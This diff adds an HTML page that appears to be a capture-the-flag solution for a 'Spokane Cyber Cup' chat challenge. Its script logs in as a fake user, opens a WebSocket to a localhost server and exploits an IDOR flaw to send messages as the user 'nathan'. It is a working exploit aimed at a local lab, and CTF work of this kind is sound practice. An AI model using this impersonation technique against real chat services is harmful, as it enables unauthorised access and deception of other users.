@@ -1,0 +1,49 @@
+<!doctype html>
+<html>
+    <head>
+        <title>sccchat solution</title>
+    </head>
+    <body>
+        <h2>Spokane Cyber Cup Chat Solution</h2>
+        <h4>Look in the web inspector console.</h4>
+        <script>
+            (async function () {
+                // Step 1: Hit the login endpoint to get a token
+                const resp = await fetch("http://localhost:8080/api/login", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json",
+                    },
+                    body: JSON.stringify({ username: "fakeuser" }),
+                });
+
+                const token = (await resp.json()).Token;
+
+                // Step 2: Open WebSocket connection
+                const ws = new WebSocket("ws://localhost:8080/api/ws");
+                ws.onopen = function () {
+                    // Step 3: Send client hello with token
+                    ws.send(
+                        JSON.stringify({
+                            Token: token,
+                        }),
+                    );
+
+                    // Step 4: Send message with username "nathan"
+                    // this exploits the IDOR vulnerability
+                    ws.send(
+                        JSON.stringify({
+                            Username: "nathan",
+                            Content: "hello from nathan",
+                        }),
+                    );
+                };
+
+                // Log all received messages to the console.
+                ws.onmessage = function (event) {
+                    console.log(JSON.parse(event.data));
+                };
+            })();
+        </script>
+    </body>
+</html>
